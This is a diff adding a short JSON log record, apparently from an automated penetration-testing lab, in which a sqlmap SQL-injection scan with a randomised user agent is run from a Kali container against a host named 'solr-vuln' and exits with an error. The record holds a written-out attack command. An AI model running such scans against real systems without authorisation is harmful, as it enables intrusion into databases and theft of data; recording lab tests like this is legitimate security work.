@@ -1,0 +1,15 @@
+{
+  "technique": "sqli",
+  "target": "solr-vuln",
+  "command": [
+    "sqlmap",
+    "-u",
+    "http://solr-vuln:8983/api/angular?id=1",
+    "--batch",
+    "--level=3",
+    "--risk=2",
+    "--output-dir=/root/output/sqlmap",
+    "--random-agent"
+  ],
+  "result": "docker exec kali sqlmap -u http://solr-vuln:8983/api/angular?id=1 --batch --level=3 --risk=2 --output-dir=/root/output/sqlmap --random-agent exited 1: "
+}
